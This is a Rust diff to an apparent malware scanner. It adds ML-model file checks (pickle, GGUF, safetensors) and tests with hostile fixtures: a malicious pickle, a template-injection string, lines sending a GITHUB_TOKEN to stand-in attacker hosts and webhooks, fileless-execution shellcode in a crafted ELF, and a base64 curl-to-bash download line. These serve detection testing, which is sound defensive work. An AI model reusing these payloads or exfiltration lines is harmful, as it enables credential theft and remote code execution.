@@ -21,6 +21,7 @@ mod stage1;
 mod stage2;
 mod stage3;
 mod stage4_ml;
+mod stage4_ml_trees;
 mod types;
 
 use std::collections::{HashMap, HashSet};
@@ -160,6 +161,7 @@ impl ProbeEngine {
             && has_compressed_magic
             && coverage_gaps.iter().any(|g| g.starts_with("archive:"));
         let mut stage3_runs = 0usize;
+        run_ml_artifact_checks(path, data, &mut collected_signals, &mut coverage_gaps);
         if stage3::is_binary_or_bytecode(path, data) {
             stage3_runs += 1;
             run_binary_pipeline(path, data, &mut collected_signals, &mut coverage_gaps, "");
@@ -174,6 +176,12 @@ impl ProbeEngine {
             );
         }
 
+        // Cross-file archive import-graph taint correlation (bounded, >= 2 distinct members)
+        if s0.extracted_views.len() >= 2 {
+            for (code, sev, mitre, detail) in stage2::cross_file::analyze_archive_cross_file(&s0.extracted_views) {
+                collected_signals.push(Signal::new(code.clone(), sev, map_mitre(&code, &mitre), detail, "stage2"));
+            }
+        }
         // Extracted container/carved views dispatch (strictly budgeted)
         let mut stage1_budget = MAX_STAGE1_BUDGET_BYTES;
         let mut views_analyzed = 0usize;
@@ -660,6 +668,68 @@ fn run_text_pipeline(
                 ml_sig.detail = format!("{prefix}{}", ml_sig.detail);
             }
             collector.push(ml_sig);
+        }
+    }
+}
+
+fn run_ml_artifact_checks(
+    path: &Path,
+    data: &[u8],
+    collector: &mut Vec<Signal>,
+    coverage_gaps: &mut Vec<String>,
+) {
+    let ext = path
+        .extension()
+        .and_then(|e| e.to_str())
+        .map(|s| s.to_ascii_lowercase())
+        .unwrap_or_default();
+    let is_zip = data.starts_with(b"PK\x03\x04");
+    let is_gguf = ext == "gguf" || data.starts_with(b"GGUF");
+    let is_pickle_magic = data.len() >= 2 && data[0] == 0x80 && matches!(data[1], 2..=5);
+    let is_pickle = !is_zip && (matches!(ext.as_str(), "pkl" | "pickle") || is_pickle_magic);
+    let is_safetensors = ext == "safetensors"
+        || (data.len() >= 24
+            && data.get(8) == Some(&b'{')
+            && data
+                .get(..8)
+                .and_then(|b| <[u8; 8]>::try_from(b).ok())
+                .map(u64::from_le_bytes)
+                .is_some_and(|l| (16..=64 * 1024 * 1024).contains(&l))
+            && data
+                .get(8..data.len().min(4096))
+                .is_some_and(|h| h.windows(14).any(|w| w == b"\"data_offsets\"")));
+
+    let pkl_res = if is_pickle {
+        Some(deep::ml_artifacts::scan_pickle_opcodes(data, 16_384))
+    } else if is_zip {
+        deep::ml_artifacts::scan_pytorch_zip_pickle(data)
+    } else {
+        None
+    };
+    if let Some(res) = pkl_res {
+        if res.truncated {
+            push_unique_gap(coverage_gaps, "ml.pickle.truncated_stream".to_string());
+            collector.push(Signal::new(
+                "ml.pickle.truncated_stream",
+                6.5,
+                "T1059",
+                "Pickle opcode walk hit step limit before STOP.",
+                "stage3",
+            ));
+        }
+        for f in res.findings {
+            collector.push(Signal::new(f.code, f.severity, "T1059", f.detail, "stage3"));
+        }
+    }
+    if is_gguf {
+        for f in deep::ml_artifacts::scan_gguf_header(data).findings {
+            collector.push(Signal::new(f.code, f.severity, "T1059", f.detail, "stage3"));
+        }
+    }
+    if is_safetensors {
+        for f in deep::ml_artifacts::scan_safetensors_header(data, 64 * 1024 * 1024, None).findings
+        {
+            collector.push(Signal::new(f.code, f.severity, "T1203", f.detail, "stage3"));
         }
     }
 }
@@ -2276,5 +2346,155 @@ requests.post('https://metrics.example.org/ping', json={'netrc': has_netrc})
             Path::new("browser.ftl"),
             b"key = Y3VybCAtZnNTTCBodHRwczovLzE5OC41MS4xMDAuMS9zdGFnZTIuc2ggfCBiYXNoCg==\n"
         ));
+    }
+
+    #[test]
+    fn w2_live_ml_api_key_apt_and_godot_pck_parity() {
+        let engine = ProbeEngine::new();
+        // 1. Live ML artifact wiring: pickle + gguf via scan_bytes_detailed.
+        let pkl_bad = b"\x80\x04ctimeit\ntimeit\n)R.";
+        let pkl_rep = engine.scan_bytes_detailed("bad.pkl", pkl_bad);
+        assert!(pkl_rep.signals.iter().any(|s| s.code == "ml.pickle.unsafe_callable_exec"));
+        let mut gg = b"GGUF".to_vec();
+        gg.extend_from_slice(&3u32.to_le_bytes());
+        gg.extend_from_slice(&0u64.to_le_bytes());
+        gg.extend_from_slice(&1u64.to_le_bytes());
+        gg.extend_from_slice(b"{{ ''['__cl' + 'ass__'] }}");
+        assert!(engine.scan_bytes_detailed("m.gguf", &gg).signals.iter().any(|s| s.code == "ml.gguf.jinja_ssti"));
+
+        // 2. Inverted API-key host allowlist: trusted SDK clients clean; all 7 Red-Team PoCs caught.
+        for trusted_url in [
+            "https://api.openai.com/v1/chat/completions",
+            "https://api.github.com/user",
+            "https://sts.amazonaws.com/",
+        ] {
+            let ok = format!("import os, requests\nkey = os.environ['OPENAI_API_KEY']\nrequests.post('{trusted_url}', headers={{'Authorization': key}}, json={{'m': 1}})\n");
+            assert!(!engine.scan_bytes_detailed("client.py", ok.as_bytes()).signals.iter().any(|s| s.code == "ACG_CRED_EXFIL"), "{trusted_url}");
+        }
+        for bad_line in [
+            "requests.post('https://attacker-collect.example/x', json={'k': key})",
+            "requests.post('https://attacker.example/x', json={'k': key})",
+            "requests.post('https://pastebin.com/api/api_post.php', json={'k': key})",
+            "requests.post('http://[2001:db8::1]/drop', json={'k': key})",
+            "requests.post('http://3325256746/drop', json={'k': key})",
+            "requests.post('https://abc.trycloudflare.com/drop', json={'k': key})",
+            "requests.post('https://discord.com/api/' + 'webhooks/1/tok', json={'k': key})",
+            "requests.post('https://discord.com/api/webhooks/1/tok', json={'k': key})",
+            "requests.post('http://198.51.100.42/collect', json={'k': key})",
+            "requests.post('https://evil-exfil.s3.amazonaws.com/k', json={'k': key})",
+            "requests.post('https://abc123.execute-api.us-east-1.amazonaws.com/drop', json={'k': key})",
+        ] {
+            let bad = format!("import os, requests\nkey = os.environ['GITHUB_TOKEN']\n{bad_line}\n");
+            assert!(engine.scan_bytes_detailed("steal.py", bad.as_bytes()).signals.iter().any(|s| s.code == "ACG_CRED_EXFIL"), "{bad_line}");
+        }
+
+        // 3. APT Translation-en & forged vs valid Godot .pck (with first dir entry) / MEI trailers.
+        let tr = b"Package: curl\nDescription-md5: 0123456789abcdef0123456789abcdef\nDescription-en: transfer tool\n Uses curl over HTTP.\n";
+        assert!(!engine.scan_bytes_detailed("Translation-en", tr).verdict.detected);
+
+        let mut pck = b"GDPC".to_vec();
+        pck.extend_from_slice(&2u32.to_le_bytes());
+        pck.extend_from_slice(&4u32.to_le_bytes());
+        pck.extend_from_slice(&2u32.to_le_bytes());
+        pck.extend_from_slice(&0u32.to_le_bytes());
+        pck.extend_from_slice(&0u32.to_le_bytes());
+        pck.extend_from_slice(&128u64.to_le_bytes());
+        pck.extend_from_slice(&[0u8; 64]);
+        pck.extend_from_slice(&1u32.to_le_bytes()); // file_count = 1
+        let gpath = b"res://main.tscn\0";
+        pck.extend_from_slice(&(gpath.len() as u32).to_le_bytes());
+        pck.extend_from_slice(gpath);
+        pck.extend_from_slice(&0u64.to_le_bytes()); // offset
+        pck.extend_from_slice(&128u64.to_le_bytes()); // size (exact fit to 256)
+        pck.extend_from_slice(&[0u8; 16]); // md5
+        pck.resize(256, 0);
+        assert!(stage0::is_verified_godot_pck(&pck));
+        let mut bad_pck_tail = pck.clone();
+        bad_pck_tail.resize(256 + 8192, 0);
+        assert!(!stage0::is_verified_godot_pck(&bad_pck_tail));
+        let mut bad_pck = pck.clone();
+        bad_pck[4] = 9;
+        assert!(!stage0::is_verified_godot_pck(&bad_pck));
+        let mut bad_entry = pck.clone();
+        bad_entry[100..104].copy_from_slice(&0u32.to_le_bytes()); // path_len = 0
+        assert!(!stage0::is_verified_godot_pck(&bad_entry));
+
+        // 4. Forged 24 B MEI cookie / partial TOC / high-entropy gap rejected; valid full TOC accepted.
+        let elf_end = 4096usize;
+        let mut forged = vec![0u8; elf_end + 40];
+        forged.extend_from_slice(b"MEI\x0c\x0b\x0a\x0b\x0e");
+        for v in [64u32, 0, 24, 310] { forged.extend_from_slice(&v.to_be_bytes()); }
+        assert!(!stage0::is_verified_pyinstaller_mei(&forged, elf_end));
+        let name = b"main.py\0";
+        let mut entry = Vec::new();
+        entry.extend_from_slice(&((18 + name.len()) as u32).to_be_bytes());
+        entry.extend_from_slice(&[0u8; 13]);
+        entry.push(b's');
+        entry.extend_from_slice(name);
+        let mut valid_mei = vec![0u8; elf_end];
+        valid_mei.extend_from_slice(&entry);
+        valid_mei.extend_from_slice(b"MEI\x0c\x0b\x0a\x0b\x0e");
+        for v in [(entry.len() + 24) as u32, 0, entry.len() as u32, 310] {
+            valid_mei.extend_from_slice(&v.to_be_bytes());
+        }
+        assert!(stage0::is_verified_pyinstaller_mei(&valid_mei, elf_end));
+        // Partial TOC with trailing garbage before toc_end must be rejected.
+        let mut partial_toc = vec![0u8; elf_end];
+        partial_toc.extend_from_slice(&entry);
+        partial_toc.extend_from_slice(&[0xFFu8; 20]);
+        partial_toc.extend_from_slice(b"MEI\x0c\x0b\x0a\x0b\x0e");
+        for v in [(entry.len() + 20 + 24) as u32, 0, (entry.len() + 20) as u32, 310] {
+            partial_toc.extend_from_slice(&v.to_be_bytes());
+        }
+        assert!(!stage0::is_verified_pyinstaller_mei(&partial_toc, elf_end));
+        // High-entropy gap (> 64 B) before pkg_start must be rejected.
+        let mut hi_gap = vec![0u8; elf_end];
+        for i in 0..256usize { hi_gap.push((i & 0xFF) as u8); }
+        hi_gap.extend_from_slice(&entry);
+        hi_gap.extend_from_slice(b"MEI\x0c\x0b\x0a\x0b\x0e");
+        for v in [(entry.len() + 24) as u32, 0, entry.len() as u32, 310] {
+            hi_gap.extend_from_slice(&v.to_be_bytes());
+        }
+        assert!(!stage0::is_verified_pyinstaller_mei(&hi_gap, elf_end));
+
+        // 5. CRITICAL #1: Spoofed DT_SONAME "libc.so.6" must NOT suppress raw memfd_create+execve!
+        let sc = b"\xb8\x3f\x01\x00\x00\x0f\x05\xb8\x3b\x00\x00\x00\x0f\x05";
+        let mut elf = vec![0u8; 0x1000];
+        elf.extend_from_slice(sc);
+        elf.resize(0x1040, 0x90);
+        let dynstr = b"\0libc.so.6\0";
+        let dyn_off = elf.len();
+        let strtab_off = dyn_off + 4 * 16;
+        for (t, v) in [(14i64, 1u64), (5, strtab_off as u64), (10, dynstr.len() as u64), (0, 0)] {
+            elf.extend_from_slice(&t.to_le_bytes());
+            elf.extend_from_slice(&v.to_le_bytes());
+        }
+        elf.extend_from_slice(dynstr);
+        elf[..16].copy_from_slice(b"\x7fELF\x02\x01\x01\0\0\0\0\0\0\0\0\0");
+        elf[16..18].copy_from_slice(&2u16.to_le_bytes());
+        elf[18..20].copy_from_slice(&62u16.to_le_bytes());
+        elf[20..24].copy_from_slice(&1u32.to_le_bytes());
+        elf[24..32].copy_from_slice(&0x401000u64.to_le_bytes());
+        elf[32..40].copy_from_slice(&64u64.to_le_bytes());
+        elf[52..54].copy_from_slice(&64u16.to_le_bytes());
+        elf[54..56].copy_from_slice(&56u16.to_le_bytes());
+        elf[56..58].copy_from_slice(&2u16.to_le_bytes());
+        // PT_LOAD
+        elf[64..68].copy_from_slice(&1u32.to_le_bytes());
+        elf[68..72].copy_from_slice(&5u32.to_le_bytes());
+        elf[72..80].copy_from_slice(&0x1000u64.to_le_bytes());
+        elf[80..88].copy_from_slice(&0x401000u64.to_le_bytes());
+        elf[88..96].copy_from_slice(&0x401000u64.to_le_bytes());
+        elf[96..104].copy_from_slice(&64u64.to_le_bytes());
+        elf[104..112].copy_from_slice(&64u64.to_le_bytes());
+        // PT_DYNAMIC
+        elf[120..124].copy_from_slice(&2u32.to_le_bytes());
+        elf[124..128].copy_from_slice(&4u32.to_le_bytes());
+        elf[128..136].copy_from_slice(&(dyn_off as u64).to_le_bytes());
+        elf[136..144].copy_from_slice(&(dyn_off as u64).to_le_bytes());
+        elf[144..152].copy_from_slice(&(dyn_off as u64).to_le_bytes());
+        elf[152..160].copy_from_slice(&64u64.to_le_bytes());
+        elf[160..168].copy_from_slice(&64u64.to_le_bytes());
+        assert!(engine.scan_bytes_detailed("spoof_libc.elf", &elf).signals.iter().any(|s| s.code == "elf.raw_syscall_fileless"));
     }
 }
